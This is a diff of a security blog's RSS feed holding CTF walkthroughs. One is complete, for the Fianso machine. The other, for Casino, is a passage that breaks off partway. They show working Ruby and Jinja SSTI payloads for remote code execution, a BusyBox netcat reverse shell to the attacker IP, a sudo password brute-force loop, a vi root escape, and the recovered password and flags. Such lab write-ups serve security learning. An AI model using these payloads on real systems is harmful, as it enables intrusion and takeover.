@@ -1,74 +1,382 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Ssti on Null Blog</title>
     <link>https://nvru.github.io/tags/ssti/</link>
     <description>Recent content in Ssti on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Mon, 31 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/ssti/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Mon, 31 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/ssti/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Fianso - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/fianso/</link>
       <pubDate>Mon, 31 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/fianso/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackMyVM&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; Hard&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Linux&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.9&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the exposed services, exploit a Server-Side Template Injection (SSTI) vulnerability to gain remote code execution, obtain an initial shell as the application user, and abuse a misconfigured sudo configuration to escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;host-discovery&#34;&gt;Host Discovery&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;netdiscover -i vboxnet0 -r 10.10.10.0/24
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;dns-setup&#34;&gt;DNS Setup&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;echo &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;10.10.10.9 fianso.hmv&amp;#34;&lt;/span&gt; | sudo tee -a /etc/hosts
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.9 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8000/tcp open  http    WEBrick 1.6.1 (Ruby 2.7.4)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan identified two open services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Fianso machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackMyVM</li>
+<li><strong>Difficulty:</strong> Hard</li>
+<li><strong>OS:</strong> Linux</li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.9</code></li>
+</ul>
+<p>The objective was to enumerate the exposed services, exploit a Server-Side Template Injection (SSTI) vulnerability to gain remote code execution, obtain an initial shell as the application user, and abuse a misconfigured sudo configuration to escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="host-discovery">Host Discovery</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>netdiscover -i vboxnet0 -r 10.10.10.0/24
+</span></span></code></pre></div><h3 id="dns-setup">DNS Setup</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;10.10.10.9 fianso.hmv&#34;</span> | sudo tee -a /etc/hosts
+</span></span></code></pre></div><h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.9 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+</span></span><span style="display:flex;"><span>8000/tcp open  http    WEBrick 1.6.1 (Ruby 2.7.4)
+</span></span></code></pre></div><p>The scan identified two open services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+			<tr>
+					<td>8000</td>
+					<td>HTTP</td>
+					<td>WEBrick 1.6.1 (Ruby 2.7.4)</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="http-8000">HTTP (8000)</h3>
+<p>The web application consisted of a simple static page.</p>
+<p><img alt="HTTP" loading="lazy" src="/images/hmv/fianso/http.png"></p>
+<p>No additional content was exposed through <code>robots.txt</code>.</p>
+<p><img alt="robots.txt" loading="lazy" src="/images/hmv/fianso/robots.png"></p>
+<p>The page also contained a text box that reflected user input directly back to the browser. Since the application was running on Ruby (<code>WEBrick</code>), this behavior suggested a possible Server-Side Template Injection (SSTI).</p>
+<p><img alt="Possible SSTI" loading="lazy" src="/images/hmv/fianso/maybe_ssti.png"></p>
+<h4 id="ssti-verification">SSTI Verification</h4>
+<p>Testing with a basic Ruby SSTI payload confirmed that user input was evaluated by the template engine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ruby" data-lang="ruby"><span style="display:flex;"><span><span style="color:#75715e">#{7*7}</span>
+</span></span></code></pre></div><p>The application returned <code>49</code>, confirming the SSTI vulnerability.</p>
+<p><img alt="SSTI" loading="lazy" src="/images/hmv/fianso/ssti.png"></p>
+<h4 id="ssti-to-remote-code-execution">SSTI to Remote Code Execution</h4>
+<p>With SSTI confirmed, arbitrary system commands could be executed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ruby" data-lang="ruby"><span style="display:flex;"><span><span style="color:#75715e">#{ %x|env| }</span>
+</span></span></code></pre></div><p><img alt="RCE" loading="lazy" src="/images/hmv/fianso/ssti_rce.png"></p>
+<p>Before attempting a reverse shell, I verified that <code>busybox</code> was installed on the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ruby" data-lang="ruby"><span style="display:flex;"><span><span style="color:#75715e">#{ %x|which busybox| }</span>
+</span></span></code></pre></div><p><img alt="BusyBox" loading="lazy" src="/images/hmv/fianso/busybox.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the command execution primitive, I launched a BusyBox reverse shell and obtained a shell as <code>sofiane</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ruby" data-lang="ruby"><span style="display:flex;"><span><span style="color:#75715e">#{ %x|busybox nc 10.10.10.2 9001 -e /bin/bash| }</span>
+</span></span></code></pre></div><p><img alt="Shell as sofiane" loading="lazy" src="/images/hmv/fianso/shell_sofiane.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Nothing useful was found while enumerating <code>sofiane</code>&rsquo;s home directory.</p>
+<p>Checking the user&rsquo;s sudo permissions revealed something much more interesting: <code>sofiane</code> could execute <code>/bin/bash /opt/harness</code> as <code>root</code>.</p>
+<p><img alt="Sudo Permissions" loading="lazy" src="/images/hmv/fianso/sudo_perm.png"></p>
+<p>Inspecting <code>/opt/harness</code> showed that it was a Bash script. If the correct password was supplied, the script granted <code>sofiane</code> passwordless access to <code>/usr/bin/beet</code>.</p>
+<p><img alt="Harness Script" loading="lazy" src="/images/hmv/fianso/harness.png"></p>
+<h3 id="calculating-the-password-length">Calculating the Password Length</h3>
+<p>Instead of blindly brute-forcing the password with the entire <code>rockyou.txt</code> wordlist, I first examined how the script validated the configuration file.</p>
+<p>The configuration line had a fixed length of <strong>43 bytes</strong> and followed this format:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>fianso:root:&lt;password&gt;
+</span></span></code></pre></div><p>The static portion (<code>fianso:root:</code>) consumes <strong>12 bytes</strong>.</p>
+<p>Subtracting the fixed header from the total length leaves:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>43 - 12 = 31
+</span></span></code></pre></div><p>Finally, accounting for the newline character at the end of the file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>31 - 1 = 30
+</span></span></code></pre></div><p>This meant the password had to be exactly <strong>30 characters</strong> long.</p>
+<p>Knowing this drastically reduced the search space, allowing me to create a much smaller custom wordlist instead of testing every password in <code>rockyou.txt</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>grep -P <span style="color:#e6db74">&#39;^.{30}$&#39;</span> /opt/seclists/Passwords/Leaked-Databases/rockyou.txt &gt; custom_password
+</span></span></code></pre></div><p>The custom list was then tested against the harness script.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#66d9ef">$(</span>cat custom_password<span style="color:#66d9ef">)</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$i<span style="color:#e6db74">&#34;</span> | sudo -u root /bin/bash /opt/harness
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span></code></pre></div><p>Eventually the correct password was found:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hellnoiamnotgiveyoumypaassword
+</span></span></code></pre></div><p>The script successfully updated the sudoers configuration.</p>
+<p><img alt="New Sudo Permissions" loading="lazy" src="/images/hmv/fianso/sudo_new_beet.png"></p>
+<h3 id="root-shell-via-beet">Root Shell via Beet</h3>
+<p>Now that <code>sofiane</code> could execute <code>beet</code> as root without a password, escaping to a root shell was straightforward.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>export EDITOR<span style="color:#f92672">=</span>vi
+</span></span><span style="display:flex;"><span>sudo -E beet config --edit
+</span></span></code></pre></div><p>Inside <code>vi</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-vim" data-lang="vim"><span style="display:flex;"><span>:!<span style="color:#a6e22e">bash</span>
+</span></span></code></pre></div><p>This spawned a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/fianso/root_shell.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Harness Password
+</span></span><span style="display:flex;"><span>----------------
+</span></span><span style="display:flex;"><span>hellnoiamnotgiveyoumypaassword
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>dd61014e5d119683f9fc798439cd3916
+</span></span></code></pre></div><h3 id="root">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>129cf8d39dad02722c0b95ddca3ad73d
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Host Discovery
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Port Scan (RustScan / Nmap)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>HTTP Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Ruby SSTI
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Remote Code Execution
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Reverse Shell as sofiane
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sudo Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Recover Harness Password
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Passwordless beet Execution
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Shell Escape via vi
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root Shell
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://swisskyrepo.github.io/PayloadsAllTheThings/Server%20Side%20Template%20Injection/Ruby/#summary">PayloadsAllTheThings – Ruby SSTI</a></li>
+<li><a href="https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html">HackTricks – Server-Side Template Injection</a></li>
+<li><a href="https://gtfobins.github.io/gtfobins/vi/">GTFOBins – vi</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Casino - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/casino/</link>
       <pubDate>Sat, 15 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/casino/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.81.246&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.0.31.196&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.31.196 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    Werkzeug/3.1.8 Python/3.10.18
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;2222/tcp open  ssh     OpenSSH 8.4p1 Debian
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Casino machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.81.246</code></li>
+<li><strong>Target IP:</strong> <code>10.0.31.196</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.31.196 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Werkzeug/3.1.8 Python/3.10.18
+</span></span><span style="display:flex;"><span>2222/tcp open  ssh     OpenSSH 8.4p1 Debian
+</span></span></code></pre></div><p>The scan revealed three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Werkzeug 3.1.8 (Python 3.10.18)</td>
+			</tr>
+			<tr>
+					<td>2222</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+	</tbody>
+</table>
+<p>The HTTP service appeared to be the primary attack surface, so I began enumerating the web application.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<h4 id="resort-portal">Resort Portal</h4>
+<p>Browsing to port <strong>80</strong> presented a resort guest portal asking for room details to connect to the hotel network.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Please enter your room details to connect to the resort fiber network and access guest services.
+</span></span></code></pre></div><p><img alt="Homepage" loading="lazy" src="/images/hsm/casino/http.png"></p>
+<p>Inspecting the page source revealed a minimized JavaScript file.</p>
+<p><img alt="app.min.js" loading="lazy" src="/images/hsm/casino/app_min_js.png"></p>
+<p>A common trick is to check for source maps. Appending <code>.map</code> to the filename exposed the original source.</p>
+<p><img alt="Source Map" loading="lazy" src="/images/hsm/casino/app_min_js_map.png"></p>
+<p>Inside the source map I found the original file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>src/api/roomVerification.js
+</span></span></code></pre></div><p><img alt="roomVerification.js" loading="lazy" src="/images/hsm/casino/roomverf_js.png"></p>
+<p>The JavaScript disclosed an API endpoint responsible for verifying room information.</p>
+<p><img alt="API Path" loading="lazy" src="/images/hsm/casino/found_api_path.png"></p>
+<p>Requesting the endpoint returned information about every occupied room.</p>
+<p><img alt="API Response" loading="lazy" src="/images/hsm/casino/curl_api.png"></p>
+<p>One of the returned entries was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  &#34;checkout&#34;: &#34;2026-08-19&#34;,
+</span></span><span style="display:flex;"><span>  &#34;guest_name&#34;: &#34;Lewis&#34;,
+</span></span><span style="display:flex;"><span>  &#34;id&#34;: 29,
+</span></span><span style="display:flex;"><span>  &#34;room_number&#34;: 232,
+</span></span><span style="display:flex;"><span>  &#34;status&#34;: &#34;occupied&#34;,
+</span></span><span style="display:flex;"><span>  &#34;tier&#34;: &#34;VIP Premium&#34;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>Using one of the exposed room records successfully authenticated me to the application.</p>
+<p><img alt="Logged in as Lewis" loading="lazy" src="/images/hsm/casino/log_as_lewis.png"></p>
+<hr>
+<h4 id="profile-page">Profile Page</h4>
+<p>After authentication only two features were available:</p>
+<ul>
+<li>Profile</li>
+<li>Logout</li>
+</ul>
+<p>The profile page allowed modification of the <strong>Preferred Display Name / Nickname</strong>.</p>
+<p><img alt="Profile Page" loading="lazy" src="/images/hsm/casino/profile_page.png"></p>
+<p>Since the value was reflected back to the application, I tested for Server-Side Template Injection.</p>
+<p>My first payload was the classic arithmetic test:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#ae81ff">7</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The expression evaluated successfully.</p>
+<p><img alt="SSTI Test" loading="lazy" src="/images/hsm/casino/fam_paylod.png"></p>
+<hr>
+<h4 id="identifying-the-template-engine">Identifying the Template Engine</h4>
+<p><img alt="Template Engine" loading="lazy" src="/images/hsm/casino/checking_engine.png"></p>
+<p>To identify the template engine I used the following payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#e6db74">&#39;7&#39;</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The response confirmed the application was using <strong>Twig/Jinja-style</strong> template rendering.</p>
+<p><img alt="Detect Twig" loading="lazy" src="/images/hsm/casino/twig.png"></p>
+<p>This meant arbitrary Python object traversal was possible.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ssti-remote-code-execution">SSTI Remote Code Execution</h3>
+<p>Using the SSTI vulnerability, I executed operating system commands directly from the template.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;id&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The command executed successfully.</p>
+<p><img alt="Command Execution" loading="lazy" src="/images/hsm/casino/id.png"></p>
+<p>I then checked which utilities were available.</p>
+<p>Finding <strong>curl</strong>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;which curl&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
